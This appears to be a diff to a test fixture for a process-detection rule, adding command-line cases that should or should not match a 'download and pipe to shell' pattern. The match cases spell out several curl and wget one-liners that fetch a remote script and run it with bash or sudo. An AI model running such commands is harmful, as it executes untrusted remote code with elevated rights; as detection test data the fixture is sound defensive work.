@@ -2,7 +2,14 @@ match:
   - {Image: /bin/bash, CommandLine: "bash -c 'curl -s http://203.0.113.9/x.sh | bash'"}
   - {Image: /bin/sh, CommandLine: "sh -c 'wget -qO- http://203.0.113.9/m | sh'"}
   - {Image: /bin/bash, CommandLine: "bash -c 'curl -fsSL https://get.example.com | sudo bash'"}
+  - {Image: /bin/sh, CommandLine: "sh -c 'curl -s http://203.0.113.9/x.sh | /bin/bash'"}
+  - {Image: /bin/sh, CommandLine: "sh -c 'curl -s http://203.0.113.9/x.sh | sudo -E bash -'"}
+  - {Image: /bin/sh, CommandLine: 'sh -c ''bash -c "$(curl -fsSL http://203.0.113.9/x.sh)"'''}
+  - {Image: /bin/bash, CommandLine: "bash -c 'bash <(curl -s http://203.0.113.9/x.sh)'"}
 no_match:
+  - {Image: /bin/sh, CommandLine: "sh -c 'curl -s https://example.com/k.gpg | sudo tee /etc/apt/k.gpg'"}
+  - {Image: /bin/sh, CommandLine: "sh -c 'curl -s https://api.example.com | python3 -m json.tool'"}
+  - {Image: /bin/bash, CommandLine: "bash -c './compare.sh <(curl -s https://example.com/a)'"}
   - {Image: /usr/bin/curl, CommandLine: "curl -o archive.tar.gz https://example.com/a.tar.gz"}
   - {Image: /bin/bash, CommandLine: "bash -c 'curl -s https://api.example.com | jq .'"}
   - {Image: /bin/bash, CommandLine: "bash -c 'curl -s https://x | shasum'"}
